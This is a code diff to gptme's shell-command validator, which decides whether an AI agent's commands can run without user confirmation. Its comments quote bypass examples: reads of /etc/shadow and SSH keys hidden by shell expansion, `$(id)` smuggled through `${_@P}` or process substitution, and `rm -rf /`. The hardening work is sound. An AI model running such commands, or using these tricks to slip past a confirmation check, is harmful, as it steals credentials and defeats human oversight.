+        absolute,
+        _resolve_symlinks(abs_token, home),
+        _resolve_symlinks(normalized, home),
+    ):
+        folded = candidate.casefold()
+        if any(
+            folded == location
+            or folded.startswith(location + "/")
+            # gptme's own backups: config.toml.orig, config.toml.<time>.bak
+            or (
+                location.endswith(_LOGIN_FILE_ENDINGS)
+                and folded.startswith(location + ".")
+            )
+            for location in locations
+        ):
+            return True
+    return False
+
+
+# Stands in a word for a parameter that only the shell can fill in.
+_UNKNOWN_VALUE = "\ue000"
+
+_PARAMETER_RE = re.compile(
+    r"(?P<name>[A-Za-z_][A-Za-z0-9_]*)|\{(?P<braced>[A-Za-z_][A-Za-z0-9_]*)\}"
+    r"|[0-9@*#?$!-]"
+)
+
+# Allowlisted commands that never open a file their arguments name.
+_ARGUMENTS_ARE_TEXT = frozenset({"echo", "pwd", "type", "which"})
+
+
+def _mark_parameters(cmd: str) -> str:
+    """Replace each parameter that bash will expand by ``_UNKNOWN_VALUE``.
+
+    Bash fills parameters in after validation, so nobody has seen yet what a word
+    with one in it says. ``/etc$UNSET/shadow`` and ``/home/$USER/.ssh/id_rsa``
+    look harmless as text, and ``echo etc/shadow; cat /$_`` plants the path
+    itself. ``$HOME`` at the start of a word stays as written: the path checks
+    know that spelling.
+    """
+    # Bash joins continued lines first: ``$HOME\\<newline>X`` is ``$HOMEX``.
+    ctx = _shell_context(cmd)
+    joined: list[str] = []
+    i = 0
+    while i < len(cmd):
+        step = 2 if cmd[i] == "\\" and ctx[i] not in (_SINGLE, _COMMENT) else 1
+        if cmd[i : i + step] != "\\\n":
+            joined.append(cmd[i : i + step])
+        i += step
+    cmd = "".join(joined)
+
+    ctx = _shell_context(cmd)
+    out: list[str] = []
+    i = 0
+    while i < len(cmd):
+        if cmd[i] == "\\" and ctx[i] not in (_SINGLE, _COMMENT):
+            out.append(cmd[i : i + 2])
+            i += 2
+            continue
+        match = (
+            _PARAMETER_RE.match(cmd, i + 1)
+            if cmd[i] == "$" and ctx[i] in (_UNQUOTED, _DOUBLE)
+            else None
+        )
+        if match is None:
+            out.append(cmd[i])
+            i += 1
+            continue
+        start = i
+        while start and cmd[start - 1] in "\"'":
+            start -= 1
+        starts_word = not start or cmd[start - 1].isspace() or cmd[start - 1] in "=<"
+        name = match["name"] or match["braced"]
+        if name == "HOME" and starts_word:
+            out.append(cmd[i : match.end()])
+        else:
+            out.append(_UNKNOWN_VALUE)
+        i = match.end()
+    return "".join(out)
+
+
+def _star_may_reach_secret(cwd: Path | None) -> bool:
+    """Whether a bare ``*`` in ``cwd`` matches a secret file or a link to one.
+
+    A file named like an option (``-r``) counts too: the shell passes it on as one.
+    """
+    from ..guards.secret_path import (  # local: avoids a cycle
+        _credential_files_scoped,
+        _is_secret_target,
+    )
+
+    @_credential_files_scoped
+    def scan() -> bool:
+        base = os.path.abspath(cwd or ".")
+        return any(
+            name.startswith("-") or _is_secret_target(os.path.join(base, name), base)
+            for name in os.listdir(base)
+            if not name.startswith(".")
+        )
+
+    try:
+        return scan()
+    except OSError:
+        return True
+
+
 def _has_sensitive_args(cmd: str, cwd: Path | None = None) -> bool:
     """Check whether any argument in the command targets a sensitive system path.
 
@@ -398,6 +924,23 @@ def _has_sensitive_args(cmd: str, cwd: Path | None = None) -> bool:
     Also covers P4: ``find /`` traverses the entire filesystem; the ``/``
     argument is caught here.
 
+    Three spellings used to hide the path from the literal-token check:
+
+    - a value attached to an option (``grep --file=/etc/shadow``,
+      ``grep -f/etc/shadow``) is scanned as an argument of its own;
+    - a ``cd`` earlier in the same command moves the directory that later
+      relative arguments are read from (``cd ~ && cat .ssh/id_rsa``), so
+      relative arguments are resolved from every directory the command can
+      be in, and a ``cd`` whose destination is unknown requires confirmation;
+    - a recursive reader (``grep -r``, ``rg``, ``find``, ``ls -R``, ``du``)
+      pointed at a directory that *contains* a credential location
+      (``grep -r AWS_SECRET ~``) requires confirmation. With no directory
+      operand it reads the current directory, which is checked the same way.
+
+    A word that the shell still has to fill in (``/etc$UNSET/shadow``, ``$FILE``)
+    may name any path or add an option, so it requires confirmation too, see
+    :func:`_mark_parameters`.
+
     Returns True if a sensitive argument is found (approval should be denied).
     """
     # Blank heredoc bodies (stdin data) *and* headers (the << / <<- opener and
@@ -409,100 +952,128 @@ def _has_sensitive_args(cmd: str, cwd: Path | None = None) -> bool:
     # whitespace), so ``cat << - /etc/shadow`` auto-approved a genuine read;
     # regex-based blanking keeps the real path visible, so it is scanned.
     cmd_blanked = _blank_heredoc_headers(_blank_heredoc_bodies(cmd))
-    try:
-        lexer = shlex.shlex(cmd_blanked, posix=True, punctuation_chars=";&|><()")
-        lexer.whitespace_split = True
-        lexer.commenters = ""
-        tokens = list(lexer)
-    except ValueError:
-        tokens = cmd_blanked.split()
+    segments = _command_segments(_mark_parameters(cmd_blanked))
 
-    # Walk all tokens after the first (which is the leading command name).
-    # punctuation_chars separates unquoted shell operators from adjacent path
-    # tokens while preserving quoted or escaped operators as literal filename
-    # characters. Compound command names also appear in this list, but command
-    # names never start with / so they are harmless.
-    for token in tokens[1:]:
-        if token and all(char in ";&|><()" for char in token):
-            continue
-        # Bare root directory — e.g. `find /` or `ls /`
-        if token == "/":
-            return True
-        # Path traversal that could escape to a sensitive directory.
-        # Catches both absolute traversal (e.g. /home/user/../../../etc/passwd)
-        # and relative traversal (e.g. ../../etc/passwd) — bash resolves the
-        # latter relative to the current working directory, which we cannot
-        # predict at validation time, so any `..` in a path is treated as
-        # potentially sensitive and requires explicit confirmation.
-        if ".." in token:
-            return True
-        # Shell pathname and brace expansion happen after validation. Literal
-        # tokens such as /e??/shadow or /{etc/shadow,tmp/file} can therefore
-        # become /etc/shadow at execution time. Require confirmation whenever
-        # a path-like argument contains expansion metacharacters; ordinary
-        # search patterns such as ``*.py`` remain eligible for auto-approval
-        # because they contain no path separator.
-        if "/" in token and any(char in token for char in "*?[{"):
-            return True
-        # Sensitive directory prefixes (absolute paths). Collapse repeated
-        # leading slashes before normalizing no-op dot segments: POSIX permits
-        # normpath() to preserve exactly two leading slashes even though the
-        # shell resolves //etc and /./etc to /etc on our supported platforms.
-        abs_token = (
-            os.path.normpath(re.sub(r"^/+", "/", token))
-            if token.startswith("/")
-            else token
-        )
-        if any(abs_token.startswith(prefix) for prefix in _SENSITIVE_PATH_PREFIXES):
-            return True
-        # Sensitive home-relative credential directories.
-        # Normalize $HOME/... and ${HOME}/... to ~/... before matching so that
-        # shell-variable spellings (cat "$HOME/.ssh/id_rsa") are caught too.
-        # Use a boundary check (exact match or followed by "/") to avoid
-        # false-positives on sibling paths like ~/.sshrc or ~/.npmrc-public.
-        normalized = token
-        home = os.path.expanduser("~")
-        if token == home or token.startswith(home + "/"):
-            normalized = "~" + token[len(home) :]
-        else:
-            for sub in ("${HOME}/", "$HOME/"):
-                if token.startswith(sub):
-                    normalized = "~/" + token[len(sub) :]
-                    break
-        # ~username/... spellings (e.g. ~root/.ssh/id_rsa) name another user's
-        # home dir; strip the username component and treat the rest as ~/...
-        # so the sensitive-dir boundary check below fires for those too.
-        if re.match(r"^~[^/]+/", normalized) and not normalized.startswith("~/"):
-            normalized = "~/" + re.sub(r"^~[^/]+/", "", normalized)
-        # Relative path arguments are interpreted from the persistent shell's
-        # effective cwd. Resolve lexical components here so a confirmed
-        # ``cd ~/.ssh`` cannot make a later ``cat id_rsa`` auto-approved.
-        if cwd is not None and not normalized.startswith(("/", "~")):
-            normalized = str(cwd.resolve() / normalized)
-            if normalized == home or normalized.startswith(home + "/"):
-                normalized = "~" + normalized[len(home) :]
-
-        # Collapse redundant separators so that $HOME//.ssh/id_rsa (→ ~//.ssh/id_rsa)
-        # still matches the ~/ prefix boundary after double-slash removal.
-        while "//" in normalized:
-            normalized = normalized.replace("//", "/")
-        # Remove no-op ./ segments (e.g. ~/./.ssh/id_rsa → ~/.ssh/id_rsa) that
-        # bash resolves at runtime but which bypass literal prefix matching.
-        while "/./" in normalized:
-            normalized = normalized.replace("/./", "/")
-        # Resolve parent-directory (..) segments within the home-relative path
-        # (e.g. ~/tmp/../.ssh/id_rsa → ~/.ssh/id_rsa).  Tokens with ".." are
-        # already caught by the path-traversal check above; this normpath pass
-        # ensures the prefix check below is also correct as belt-and-suspenders.
-        if ".." in normalized:
-            normalized = os.path.normpath(normalized)
+    # Every directory the shell can be in when a given segment runs. A ``cd``
+    # adds its destination rather than replacing the start directory: a
+    # subshell, pipeline or failed ``cd`` leaves the old directory in effect,
+    # so checking all of them never under-approximates.
+    cwds: list[Path | None] = [cwd]
+    star_reaches_secret: bool | None = None  # listed at most once per command
+    for index, (segment, targets, quoted) in enumerate(segments):
         if any(
-            normalized == prefix or normalized.startswith(prefix + "/")
-            for prefix in _SENSITIVE_HOME_DIRS
+            _UNKNOWN_VALUE in target or _token_is_sensitive(target, base)
+            for target in targets
+            for base in cwds
         ):
             return True
+        if not segment:
+            continue
+        name, args = segment[0], segment[1:]
+        candidates: list[tuple[str, bool]] = []
+        patterns: set[int] = set()
+        if name in ("grep", "rg", "ag"):
+            patterns = _split_search_args(name, args)[1]
+        for arg_index, token in enumerate(args):
+            # find's name patterns are matched by find, not read as files.
+            # A quoted '*.py' must not become a cwd-wide credential glob.
+            if (
+                name == "find"
+                and arg_index > 0
+                and args[arg_index - 1]
+                in (
+                    "-name",
+                    "-iname",
+                    "-path",
+                    "-ipath",
+                    "-regex",
+                    "-iregex",
+                    "-lname",
+                    "-ilname",
+                )
+            ):
+                continue
+            # A quoted search pattern is a regex for grep, never a glob.
+            # A word with no glob metacharacter reaches grep unchanged, quoted or not.
+            candidates.append(
+                (
+                    token,
+                    arg_index in patterns
+                    and (quoted[arg_index + 1] or not any(c in token for c in "*?[{")),
+                )
+            )
+            if (value := _attached_option_value(name, token)) is not None:
+                candidates.append((value, False))
+        skip_name_rule = _only_reports_names(name, args)
+        # A bare ``*`` can match any visible name, so look at what it matches
+        # in the start directory; ``reads_secret`` checks subdirectories for
+        # recursive readers like ``grep -r KEY *``.
+        star_is_harmless = False
+        if (
+            not skip_name_rule
+            and len(cwds) == 1
+            and any(token and not token.strip("*") for token in args)
+        ):
+            if star_reaches_secret is None:
+                star_reaches_secret = _star_may_reach_secret(cwd)
+            star_is_harmless = not star_reaches_secret
+        for token, is_pattern in candidates:
+            if any(
+                _token_is_sensitive(
+                    token,
+                    base,
+                    is_pattern=is_pattern,
+                    skip_name_rule=skip_name_rule
+                    or (not token.strip("*") and star_is_harmless),
+                )
+                for base in cwds
+            ):
+                return True
+        # Any argument, not only the ones that name a path: an unquoted value is
+        # split into words, so ``echo 'x -exec id {} +'; find . -name $_`` adds
+        # an action. ``cd`` alone does no harm, what follows it is judged below.
+        if name != "cd" and name not in _ARGUMENTS_ARE_TEXT:
+            if any(_UNKNOWN_VALUE in arg for arg in args):
+                return True
+
+        if name == "cd":
+            destinations = _cd_destinations(args, cwds)
+            if destinations is None:
+                # Unknown destination: anything after it may read from it.
+                if index + 1 < len(segments):
+                    return True
+            else:
+                cwds.extend(d for d in destinations if d not in cwds)
+        elif _is_recursive_reader(name, args):
+            roots = _recursive_roots(name, args)
+            for root in roots:
+                if any(_contains_sensitive_location(root, base) for base in cwds):
+                    return True
 
     return False
+
+
+def _resolve_symlinks(normalized: str, home: str) -> str:
+    """Return the absolute symlink target of a normalized path.
+
+    ``os.path.realpath`` resolves the components that exist, so a symlinked
+    directory is followed even when the leaf does not exist yet. Keep the
+    absolute spelling: mapping back to ~ would hide system ancestors when
+    home is nested inside a protected directory (e.g. /root/app).
+    """
+    if normalized == "~":
+        absolute = home
+    elif normalized.startswith("~/"):
+        absolute = os.path.join(home, normalized[2:])
+    elif normalized.startswith("/"):
+        absolute = normalized
+    else:
+        return normalized
+    return os.path.realpath(absolute)
+
+
+# The only parameter expansion the substitution scanner treats as inert.
+_PLAIN_PARAM_RE = re.compile(r"\$\{[A-Za-z_][A-Za-z0-9_]*\}")
 
 
 def _has_command_substitution(cmd: str) -> bool:
@@ -525,142 +1096,111 @@ def _has_command_substitution(cmd: str) -> bool:
     single quotes.  The fix adds ``in_double`` tracking and gates single-quote
     transitions on ``not in_double``.
 
-    Returns True if executable backtick, ``$(...)`` or ``<(...)``/``>(...)``
-    process-substitution syntax is found.
+    Returns True if executable backtick, ``$(...)``, ``<(...)``/``>(...)``
+    process-substitution, ``$[...]`` arithmetic or any ``${...}`` other than a
+    plain ``${NAME}`` reference is found.
     """
-    # Walk the string tracking both single- and double-quote context.
-    in_single = False
-    in_double = False
+    # A heredoc body is not shell syntax: ``#`` does not start a comment and
+    # quotes are literal, but an *unquoted* heredoc still expands ``$(...)``
+    # and backticks. Two things are needed:
+    #   1. classify the body positions as unquoted so a substitution there is
+    #      never mistaken for comment or string data, and
+    #   2. blank the body *before* computing the shared quote state, so an
+    #      apostrophe in the body cannot open a string that swallows the
+    #      commands after the terminator.
+    # (Conservative for quoted delimiters: it forces a confirmation prompt
+    # instead of auto-approving.)
+    heredoc_body = bytearray(len(cmd))
+    heredoc_regions = _find_heredoc_regions(cmd)
+    masked = list(cmd)
+    for start, end in heredoc_regions:
+        heredoc_body[start:end] = b"\x01" * (end - start)
+        for k in range(start, end):
+            if masked[k] != "\n":
+                masked[k] = " "
+    # Reuse the shared, ANSI-C-aware quote classifier so this scanner cannot
+    # disagree with ``_find_quotes`` about where a string starts or ends.
+    ctx = _shell_context("".join(masked))
     i = 0
-    while i < len(cmd):
+    n = len(cmd)
+    while i < n:
+        kind = _UNQUOTED if heredoc_body[i] else ctx[i]
+        # Plain single quotes and comments are literal; nothing substitutes.
+        if kind == _SINGLE or kind == _COMMENT:
+            i += 1
+            continue
         c = cmd[i]
-        # Escape sequences: only active outside single quotes (bash rule)
-        if c == "\\" and not in_single and i + 1 < len(cmd):
+        # Escape sequences: active outside plain single quotes (so also inside
+        # ANSI-C strings and double quotes). The escaped character is literal.
+        if c == "\\" and i + 1 < n:
             i += 2
             continue
-        # Single quote: open/close ONLY when not already inside double quotes.
-        # Inside a double-quoted string, ' is a literal character in bash.
-        if c == "'" and not in_double:
-            in_single = not in_single
-        # Double quote: open/close ONLY when not already inside single quotes
-        elif c == '"' and not in_single:
-            in_double = not in_double
-        # Backticks and $(...) substitute when not inside single quotes. Both
-        # still substitute inside double-quoted strings.
-        elif not in_single and (c == "`" or cmd.startswith("$(", i)):
+        # Inside an ANSI-C string nothing substitutes.
+        if kind == _ANSI_C:
+            i += 1
+            continue
+        # Backticks and $(...) substitute outside single quotes, including
+        # inside double-quoted strings.
+        if c == "`":
             return True
+        if c == "$":
+            # Bash drops a backslash-newline before parsing, so ``$\<newline>(``
+            # is ``$(``: look past continuations for the expansion character.
+            j = i + 1
+            while cmd.startswith("\\\n", j):
+                j += 2
+            nxt = cmd[j : j + 1]
+            if nxt == "(":
+                return True
+            # Expansions that re-evaluate a value run commands too, and the
+            # value can be planted by an earlier allowlisted command through
+            # ``$_``: ``echo '$(id)' && echo "${_@P}"`` prompt-expands it, and
+            # ``echo 'a[$(id)]' && echo "${!_}"`` (or ``$[_]``) evaluates it as
+            # an array subscript. Only a plain, unsplit ``${NAME}`` is inert.
+            if nxt == "[":
+                return True
+            if nxt == "{" and (j != i + 1 or not _PLAIN_PARAM_RE.match(cmd, i)):
+                return True
         # Process substitution <(...) / >(...) runs a command too, but unlike
-        # $(...) it is inert inside double quotes, so both quote contexts
-        # suppress it. Without this, `rg pattern <(sh -c id)` auto-approved:
-        # the inner command never appears at a separator cmd_regex looks for.
-        elif (
-            not in_single
-            and not in_double
-            and (cmd.startswith("<(", i) or cmd.startswith(">(", i))
-        ):
+        # $(...) it is inert inside double quotes, so only unquoted positions
+        # count. Without this, `rg pattern <(sh -c id)` auto-approved: the
+        # inner command never appears at a separator cmd_regex looks for.
+        if kind == _UNQUOTED and (cmd.startswith("<(", i) or cmd.startswith(">(", i)):
             return True
         i += 1
     return False
 
 
-# Heredoc opener plus optional attached ``-`` (indent) flag plus the delimiter
-# word. ``<<<`` (here-string) is excluded via ``(?<!<)...(?!<)`` because an
-# unquoted here-string takes a real filename operand that must stay visible:
-# for a run ``<<<``, neither ``<<`` start position passes both lookarounds,
-# so nothing is blanked and the operand reaches the sensitive-path scan.
-_HEREDOC_HEADER = re.compile(
-    r"(?<!<)<<(?!<)-?\s*(?:\"[^\"\n]+\"|'[^'\n]+'|[^\s;&|<>]+)"
-)
-
-
-def _blank_heredoc_bodies(cmd: str) -> str:
-    """Replace heredoc bodies with blanks, preserving offsets.
-
-    Heredoc content is *data* fed to a command's stdin, not command
-    arguments. Leaving it in place would make a body line such as
-    ``-exec`` look like a flag to the permitted-flag checker.
-    """
-    regions = _find_heredoc_regions(cmd)
-    if not regions:
-        return cmd
-
-    chars = list(cmd)
-    for start, end in regions:
-        for i in range(start, min(end, len(chars))):
-            if chars[i] != "\n":
-                chars[i] = " "
-    return "".join(chars)
-
-
-def _blank_heredoc_headers(cmd: str) -> str:
-    """Blank heredoc opener + delimiter words, preserving everything else.
-
-    Heredoc openers (``<<`` / ``<<-`` and the delimiter word) are shell
-    syntax, not filesystem arguments. Blanking them keeps a path-like
-    delimiter (``cat <<- /etc/shadow``) out of the sensitive-path scan.
-
-    Critically, only the *attached* ``<<-`` form treats the following word as
-    a delimiter. In the spaced ``<< -`` form bash treats ``-`` *itself* as the
-    delimiter and the next token as a real argument, so ``cat << - /etc/shadow``
-    genuinely reads ``/etc/shadow`` and must remain visible to the scan. The
-    regex handles this because the optional ``-`` is attached to ``<<`` with no
-    intervening whitespace; a spaced ``-`` is matched only as the delimiter word
-    and any further token after it is untouched.
-    """
-    chars = list(cmd)
-    quoted_regions = _find_quotes(cmd)
-    for match in _HEREDOC_HEADER.finditer(cmd):
-        # Keep the same lexical guards as ``_find_heredoc_regions``. Quoted or
-        # escaped apparent openers are data, not heredoc syntax. In particular,
-        # ``cat \<< /etc/shadow`` leaves one real ``<`` redirection whose path
-        # must remain visible to the sensitive-argument scan.
-        if _is_in_quoted_region(match.start(), quoted_regions):
-            continue
-        backslashes = 0
-        pos = match.start() - 1
-        while pos >= 0 and cmd[pos] == "\\":
-            backslashes += 1
-            pos -= 1
-        if backslashes % 2:
-            continue
-
-        for i in range(match.start(), match.end()):
-            if chars[i] != "\n":
-                chars[i] = " "
-    return "".join(chars)
-
-
 def _blank_shell_comments(cmd: str) -> str:
     """Replace unquoted shell comments with blanks, preserving newlines."""
+    # Shared classifier: ANSI-C strings are single-quoted contexts, so a ``#``
+    # inside ``$'...'`` is not a comment (a private scanner used to blank it).
+    ctx = _shell_context(cmd)
     chars = list(cmd)
-    in_single = in_double = in_comment = False
-    i = 0
-    while i < len(cmd):
-        char = cmd[i]
-        if in_comment:
-            if char == "\n":
-                in_comment = False
-            else:
-                chars[i] = " "
-            i += 1
-            continue
-        if char == "\\" and not in_single and i + 1 < len(cmd):
-            i += 2
-            continue
-        if char == "'" and not in_double:
-            in_single = not in_single
-        elif char == '"' and not in_single:
-            in_double = not in_double
-        elif (
-            char == "#"
-            and not in_single
-            and not in_double
-            and (i == 0 or cmd[i - 1].isspace() or cmd[i - 1] in ";&|")
-        ):
+    for i, kind in enumerate(ctx):
+        if kind == _COMMENT and chars[i] != "\n":
             chars[i] = " "
-            in_comment = True
-        i += 1
     return "".join(chars)
+
+
+def _has_ansi_c_or_locale_string(cmd: str) -> bool:
+    """Whether ``cmd`` contains an unquoted ``$'...'`` or ``$"..."`` string.
+
+    Bash decodes ANSI-C escapes (``$'\\x2fetc'`` is ``/etc``) and strips the
+    ``$`` of a locale string before running the command, but every check in
+    :func:`is_allowlisted` reads the text as written. Rather than re-implement
+    bash's decoding, refuse auto-approval: the command falls through to the
+    normal confirmation prompt.
+    """
+    ctx = _shell_context(cmd)
+    for i, char in enumerate(cmd):
+        if ctx[i] == _ANSI_C:
+            return True
+        if char == "$" and ctx[i] == _UNQUOTED:
+            nxt = _skip_line_continuations(cmd, i + 1)
+            if cmd[nxt : nxt + 1] == '"':
+                return True
+    return False
 
 
 def is_allowlisted(cmd: str, cwd: Path | None = None) -> bool:
@@ -671,7 +1211,9 @@ def is_allowlisted(cmd: str, cwd: Path | None = None) -> bool:
        transparent wrappers (``time``, ``timeout N``, ``nohup``, ``env -i``,
        ``nice -n N``, ``stdbuf``, ``command``, ``builtin``)
     2. No file redirections (>, >>) - these can write malicious content
-    3. No sensitive path arguments (e.g. /etc/shadow, /root/, /proc/)
+    3. No sensitive path arguments (e.g. /etc/shadow, /root/, /proc/), no reader
+       that reaches a secret file (``grep -r KEY .``), and no file operand that
+       only bash can expand (``cat $X``)
     4. No executable shell command substitution
     5. Every flag must be in its binary's *permitted* flag set
 
@@ -683,6 +1225,12 @@ def is_allowlisted(cmd: str, cwd: Path | None = None) -> bool:
     the command — it falls through to the normal confirmation prompt. See
     ``gptme/tools/shell_flags.py`` for the tables and the rationale.
     """
+    # A command line with more than one heredoc is not modelled by the region
+    # finder: a later body can stay unmasked and hide a substitution behind a
+    # leading ``#``. Refuse auto-approval rather than risk a bypass.
+    if _has_multiple_heredoc_openers(cmd):
+        return False
+
     # Heredoc bodies are data, not command segments or arguments. Keep the
     # original command for substitution/redirection checks below: an unquoted
     # heredoc body can itself perform command substitution.
@@ -702,6 +1250,11 @@ def is_allowlisted(cmd: str, cwd: Path | None = None) -> bool:
     # File redirections with allowlisted commands can be used to write malicious content
     # Example: echo "malicious_code" > /tmp/exploit.sh
     if _has_file_redirection(cmd):
+        return False
+
+    # Every check below reads the command as written. Bash decodes $'...' and
+    # $"..." first, so a path spelled with them hides from all of them.
+    if _has_ansi_c_or_locale_string(cmd_without_heredoc_data):
         return False
 
     # P1/P4: Check for sensitive path arguments (e.g. /etc/shadow, /root/, /)
@@ -726,45 +1279,31 @@ def is_allowlisted(cmd: str, cwd: Path | None = None) -> bool:
     # Heredoc bodies and shell comments are data, not arguments, so use the
     # blanked command — otherwise inert text starting with `-` would look like
     # a flag and force an unnecessary confirmation prompt.
-    return flags_permitted(cmd_without_inert_data)
+    if not flags_permitted(cmd_without_inert_data):
+        return False
+
+    # Last, because it lists directories: the check guardrails uses.
+    from ..guards.secret_path import reads_secret  # local: avoids a cycle
+
+    return not reads_secret(cmd, cwd)
 
 
-def is_denylisted(cmd: str) -> tuple[bool, str | None, str | None]:
-    """Check if a command contains dangerous patterns that should be denied.
+# Appended to every shell-command denial. A denied pattern rejects the whole
+# invocation before anything runs, but in an ``a && b && c`` chain the model
+# would otherwise assume (normal shell semantics) that earlier steps ran.
+NOT_EXECUTED_NOTE = "Nothing was executed: the whole command was rejected."
 
-    Only checks actual commands, not content in quoted strings or heredocs.
 
-    Returns:
-        tuple[bool, str | None, str | None]: (is_denied, reason_if_denied, matched_command)
-    """
-    # Find both quoted regions and heredoc regions in the original command
-    # (heredocs require newlines to be detected properly)
-    quoted_regions = _find_quotes(cmd)
-    heredoc_regions = _find_heredoc_regions(cmd)
+def format_denial(message: str) -> str:
+    """Format a shell-command denial so it states that nothing ran."""
+    return f"{message}\n\n{NOT_EXECUTED_NOTE}"
 
-    # Combine all safe regions
-    safe_regions = quoted_regions + heredoc_regions
 
-    # Check deny groups against the original command
-    # We don't normalize because it would break heredoc detection
-    for patterns, reason in deny_groups:
-        for pattern in patterns:
-            for match in re.finditer(pattern, cmd, re.IGNORECASE):
-                # Skip quoted/heredoc text. Keep scanning so a later
-                # unquoted occurrence (echo '...'; rm -rf /) still matches.
-                if _is_in_quoted_region(match.start(), safe_regions):
-                    continue
-                # `)` is a grouping delimiter only when unquoted. Quoted
-                # data such as echo '(rm -rf /)' is skipped via match.start()
-                # above; this also rejects mixed cases where the command is
-                # unquoted but the `)` that completed the match is data.
-                if match.group(0).endswith(")") and _is_in_quoted_region(
-                    match.end() - 1, safe_regions
-                ):
-                    continue
-                return True, reason, match.group(0)
-
-    return False, None, None
+def format_denylist_denial(
+    matched_cmd: str | None, reason: str | None, label: str = "Command denied"
+) -> str:
+    """Format the message for a command rejected by :func:`is_denylisted`."""
+    return format_denial(f"{label}: `{matched_cmd}`\n\n{reason}")
 
 
 def shell_allowlist_hook(
@@ -832,18 +1371,27 @@ def check_with_shellcheck(cmd: str) -> tuple[bool, bool, str]:
     Run shellcheck on command if available.
 
     Returns: Tuple of (has_issues: bool, should_block: bool, message: str)
-    - has_issues: True if any shellcheck issues found
-    - should_block: True if critical error codes found that should prevent execution
-    - message: Description of issues found
+    - has_issues: True if there are findings to show
+    - should_block: True if the command is broken and must not run
+    - message: Description of the findings
+
+    Blocks on ``error``-severity findings, which mean the command is broken
+    or wrong rather than unidiomatic: parse errors (an unclosed quote, a
+    heredoc without its terminator) and bugs like unquoted ``$@`` or a
+    string compared with ``-eq``. Also blocks on the codes in
+    GPTME_SHELLCHECK_ERROR_CODES (default: SC1011, SC2006). Other findings (style, quoting advice) are hidden: in
+    one-off agent commands they were nearly always ignored and only cost
+    context. Show them with GPTME_SHELLCHECK_WARNINGS=1.
+
+    SC2284 is never blocking: shellcheck 0.9.x reports it with error
+    severity and fires it on literal ``==``/``===`` arguments (e.g.
+    ``echo ===``), which would reject a valid command outright.
 
     Note:
         - Requires shellcheck (sudo apt install shellcheck)
         - Can be disabled with GPTME_SHELLCHECK=off
         - Non-blocking if shellcheck unavailable
-        - SC2164 (cd error handling) excluded by default
         - Custom excludes via GPTME_SHELLCHECK_EXCLUDE (comma-separated codes)
-        - Error codes via GPTME_SHELLCHECK_ERROR_CODES (comma-separated, default: SC2006)
-        - Error codes block execution, other codes show warnings only
     """
     # Check if disabled via environment variable
     if os.environ.get("GPTME_SHELLCHECK", "").lower() in ("off", "false", "0"):
@@ -853,7 +1401,7 @@ def check_with_shellcheck(cmd: str) -> tuple[bool, bool, str]:
     if not shutil.which("shellcheck"):
         return False, False, ""
 
-    # Default excluded codes
+    # Default excluded codes (only matter with GPTME_SHELLCHECK_WARNINGS)
     # SC2002: Useless cat. Consider 'cmd < file | ..' or 'cmd file | ..' instead
     # SC2016: Expressions don't expand in single quotes, use double quotes for that.
     # SC2164: Use 'cd ... || exit' in case cd fails (too noisy for interactive commands)
@@ -863,15 +1411,21 @@ def check_with_shellcheck(cmd: str) -> tuple[bool, bool, str]:
     custom_excludes = os.environ.get("GPTME_SHELLCHECK_EXCLUDE", "").split(",")
     custom_excludes = [code.strip() for code in custom_excludes if code.strip()]
 
+    # Codes that are reported but never block execution.
+    # SC2284 ("Use [ x = y ] to compare values") is a style hint, but
+    # shellcheck 0.9.x (e.g. Ubuntu 24.04) reports it with error severity
+    # and fires it on literal `==`/`===` arguments, e.g. `echo ===` used as
+    # a section separator. Blocking that rejects a valid command outright.
+    non_blocking_codes = {"SC2284"}
+
     # Combine default and custom excludes
     all_excludes = default_excludes + custom_excludes
     exclude_str = ",".join(all_excludes)
 
-    # Default error codes (should block execution)
+    # Codes that block besides error-severity findings
     # SC1011: This apostrophe terminated the single quoted string!
-    # SC1073: Couldn't parse this single quoted string. Fix to allow more checks.
     # SC2006: Use $(...) notation instead of legacy backticks (causes formatting issues in commits/PRs)
-    default_error_codes = ["SC1011", "SC1073", "SC2006"]
+    default_error_codes = ["SC1011", "SC2006"]
 
     # Get custom error codes from environment variable
     custom_error_codes_str = os.environ.get("GPTME_SHELLCHECK_ERROR_CODES", "")
@@ -879,13 +1433,20 @@ def check_with_shellcheck(cmd: str) -> tuple[bool, bool, str]:
         custom_error_codes = [
             code.strip() for code in custom_error_codes_str.split(",") if code.strip()
         ]
-        error_codes = list(set(default_error_codes + custom_error_codes))
+        error_codes = set(default_error_codes + custom_error_codes)
     else:
-        error_codes = default_error_codes
+        error_codes = set(default_error_codes)
+    show_warnings = os.environ.get("GPTME_SHELLCHECK_WARNINGS", "").lower() in (
+        "1",
+        "true",
+        "on",
+    )
 
     # Write command to temp file
 
-    with tempfile.NamedTemporaryFile(mode="w", suffix=".sh", delete=False) as f:
+    with tempfile.NamedTemporaryFile(
+        encoding="utf-8", mode="w", suffix=".sh", delete=False
+    ) as f:
         f.write("#!/bin/bash\n")
         f.write(cmd)
         temp_path = f.name
@@ -906,29 +1467,37 @@ def check_with_shellcheck(cmd: str) -> tuple[bool, bool, str]:
 
         if result.returncode != 0 and result.stdout:
             output = result.stdout.replace(temp_path, "<command>")
+            # gcc format: <file>:<line>:<col>: <severity>: <message> [SCxxxx]
+            findings = [
+                (match.group(1), match.group(2), line)
+                for line in output.splitlines()
+                if (match := re.search(r": (\w+): .*\[(SC\d+)\]$", line))
+            ]
+            blocking = [
+                (code, line)
+                for severity, code, line in findings
+                if code not in non_blocking_codes
+                and (code in error_codes or severity == "error")
+            ]
 
-            # Extract error codes from shellcheck output
-
-            triggered_codes = set()
-            for line in output.splitlines():
-                # Match shellcheck error codes (e.g., SC2006, SC2086)
-                match = re.search(r"\[SC\d+\]", line)
-                if match:
-                    # Extract just the code (e.g., "SC2006")
-                    code = match.group().strip("[]")
-                    triggered_codes.add(code)
-
-            # Check if any triggered codes are error codes (should block)
-            blocking_codes = triggered_codes.intersection(set(error_codes))
-
-            if blocking_codes:
-                # Critical issues that should block execution
-                codes_str = ", ".join(sorted(blocking_codes))
-                message = f"Shellcheck found critical issues that prevent execution:\n{md_codeblock('', output)}\n\nBlocking codes: {codes_str}"
+            if blocking:
+                codes_str = ", ".join(sorted({code for code, _ in blocking}))
+                lines = "\n".join(line for _, line in blocking)
+                message = f"Shellcheck found critical issues that prevent execution:\n{md_codeblock('', lines)}\n\nBlocking codes: {codes_str}"
+                if any(code == "SC1044" for code, _ in blocking):
+                    message += (
+                        "\n\nA here document is missing its end marker (it "
+                        "must be alone on its line, unindented unless <<- is "
+                        "used). Bash would have run it with whatever came "
+                        "after as its content. To write a file, the save tool "
+                        "avoids quoting and heredoc pitfalls."
+                    )
                 return True, True, message
-            # Non-critical warnings
